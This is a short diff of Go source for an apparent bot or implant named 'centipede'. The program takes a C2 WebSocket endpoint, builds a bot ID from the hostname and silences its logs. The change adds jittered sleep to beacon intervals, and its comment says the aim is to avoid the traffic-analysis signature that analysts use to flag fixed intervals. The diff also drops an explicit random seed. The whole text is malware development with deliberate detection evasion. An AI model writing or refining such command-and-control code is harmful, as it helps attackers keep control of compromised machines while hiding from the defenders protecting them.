@@ -49,6 +49,19 @@ func defaultConfig() *Config {
 	}
 }
 
+// jitteredSleep sleeps for a random duration in [base/2, base*3/2], making
+// beacon intervals non-deterministic. Fixed intervals are the easiest NTA
+// signature for an analyst to flag.
+func jitteredSleep(base time.Duration) {
+	half := int64(base) / 2
+	if half <= 0 {
+		time.Sleep(base)
+		return
+	}
+	jitter := time.Duration(rand.Int63n(int64(base)))
+	time.Sleep(time.Duration(half) + jitter)
+}
+
 func main() {
 	configPath := flag.String("config", "/etc/centipede.conf", "Config file path")
 	c2Endpoint := flag.String("c2", "", "C2 WebSocket endpoint")
@@ -74,8 +87,6 @@ func main() {
 	} else {
 		log.SetOutput(os.NewFile(0, os.DevNull))
 	}
-
-	rand.Seed(time.Now().UnixNano())
 
 	botID := fmt.Sprintf("%s-%s-%d",
 		strings.ReplaceAll(common.GetHostname(), ".", "-"),
